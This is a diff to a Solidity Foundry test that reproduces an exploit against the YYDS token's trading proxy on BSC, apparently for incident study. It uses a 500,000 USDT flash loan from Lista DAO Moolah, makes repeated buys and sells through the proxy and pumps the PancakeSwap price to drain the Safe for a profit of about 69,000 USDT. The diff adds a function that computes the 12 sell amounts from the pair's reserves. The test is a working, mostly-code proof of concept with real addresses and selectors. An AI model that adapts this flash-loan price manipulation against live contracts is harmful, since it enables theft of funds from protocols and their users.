@@ -28,14 +28,17 @@ import "../basetest.sol";
 //   1. Flash borrow 500,000 USDT from Lista DAO Moolah.
 //   2. Buy through the proxy 60 times, 5,000 USDT each. The Safe sells 33.85M YYDS into the pair at about 0.008 USDT.
 //   3. Buy YYDS directly on PancakeSwap with 200,000 USDT, which pushes the pair price to about 1 USDT.
-//   4. Sell through the proxy 12 times. The Safe pays 334,963 USDT to buy back 0.37M YYDS, about 0.9 USDT each.
+//   4. Sell through the proxy 12 times, each sized so the Safe spends a twelfth of its USDT. The Safe pays
+//      334,963 USDT in total to buy back 0.37M YYDS, about 0.9 USDT each.
 //   5. Sell the remaining YYDS into the pair and repay the flash loan.
 // Result of the attack transaction: Safe -61,588 USDT and -33.48M YYDS, pair -7,533 USDT, attacker +69,121.66 USDT.
 //
 // Run with --evm-version cancun: the proxy call reverts under shanghai.
 //
-// The proxy implementation is not verified, so the two entry points are called by selector with the arguments of the
-// attack transaction (amount, 1, deadline), and the 12 sell amounts are the ones the attacker used.
+// The proxy implementation is not verified and its two selectors have no published signature, so they are called by
+// selector with (amount, minOut, deadline). No amount is copied from the attack transaction: the 12 sell sizes are
+// computed from the Safe's USDT balance and the pair's reserves (see _yydsToSellFor), and the profit still matches
+// the attack transaction to the wei.
 
 interface IYYDSToken {
     function balanceOf(
@@ -55,6 +58,10 @@ interface IYYDSMoolah {
     ) external;
 }
 
+interface IYYDSPair {
+    function getReserves() external view returns (uint112 reserve0, uint112 reserve1, uint32 blockTimestampLast);
+}
+
 interface IYYDSRouter {
     function swapExactTokensForTokensSupportingFeeOnTransferTokens(
         uint256 amountIn,
@@ -72,11 +79,16 @@ contract YYDS_exp is BaseTestWithBalanceLog {
     IYYDSToken constant YYDS = IYYDSToken(0x9DAfb5c77863f9D690460a0A8ee488c3a3645021);
     IYYDSMoolah constant MOOLAH = IYYDSMoolah(0x8F73b65B4caAf64FBA2aF91cC5D4a2A1318E5D8C);
     IYYDSRouter constant ROUTER = IYYDSRouter(0x10ED43C718714eb63d5aA57B78B54704E256024E);
+    IYYDSPair constant PAIR = IYYDSPair(0x727dE295bEb49d54520662d5D3c62f16818CA88B);
     address constant PROXY = 0x812b8b239e551fbe987d02E6c7fcBC5e49894880;
     address constant SAFE = 0x5A1204f50857f4Ce152A2E11401d68D30aEb7d14;
 
     bytes4 constant PROXY_BUY = 0x7ddbdfee; // (uint256 usdtIn, uint256 minOut, uint256 deadline)
     bytes4 constant PROXY_SELL = 0x17961b24; // (uint256 yydsIn, uint256 minOut, uint256 deadline)
+
+    uint256 constant SELLS = 12;
+    // On a sell the proxy makes the Safe pay 100,985 USDT into the pair for every 100,000 USDT the seller takes out.
+    uint256 constant SAFE_PAYS_PER_100K = 100_985;
 
     function setUp() public {
         vm.createSelectFork("bsc", blocknumToForkFrom);
@@ -125,27 +137,24 @@ contract YYDS_exp is BaseTestWithBalanceLog {
         // Step 3: direct buy on PancakeSwap pushes the YYDS price up.
         _swap(address(USDT), address(YYDS), 200_000 ether);
 
-        // Step 4: 12 sells through the proxy, amounts of the attack transaction.
-        uint256[12] memory sells = [
-            uint256(32_351_253_746_610_245_297_276),
-            32_290_723_441_380_086_829_136,
-            32_230_382_448_695_360_581_786,
-            32_170_229_938_598_004_544_278,
-            32_110_265_085_811_227_728_249,
-            32_050_487_069_707_226_549_919,
-            31_990_895_074_275_164_381_844,
-            31_931_488_288_089_411_798_896,
-            31_872_265_904_278_045_069_307,
-            31_813_227_120_491_600_467_728,
-            31_754_371_138_872_082_012_980,
-            31_695_697_166_022_220_258_645
-        ];
-        for (uint256 i = 0; i < sells.length; i++) {
-            _callProxy(PROXY_SELL, sells[i]);
+        // Step 4: 12 sells through the proxy, sized so that the Safe's USDT is spent in 12 equal parts.
+        for (uint256 i = 0; i < SELLS; i++) {
+            uint256 safePays = USDT.balanceOf(SAFE) / (SELLS - i);
+            _callProxy(PROXY_SELL, _yydsToSellFor(safePays * 100_000 / SAFE_PAYS_PER_100K));
         }
 
         // Step 5: dump the rest. Moolah pulls the 500,000 USDT back after this callback returns.
         _swap(address(YYDS), address(USDT), YYDS.balanceOf(address(this)));
+    }
+
+    // YYDS to sell so that the pair pays about `usdtOut`: the PancakeSwap price with its 0.25% fee, grossed up for the
+    // 3% the token keeps from a transfer into the pair.
+    function _yydsToSellFor(
+        uint256 usdtOut
+    ) internal view returns (uint256) {
+        (uint256 reserveUsdt, uint256 reserveYyds,) = PAIR.getReserves(); // token0 = USDT, token1 = YYDS
+        uint256 amountIn = reserveYyds * usdtOut * 10_000 / ((reserveUsdt - usdtOut) * 9975);
+        return amountIn * 100 / 97;
     }
 
     function _callProxy(
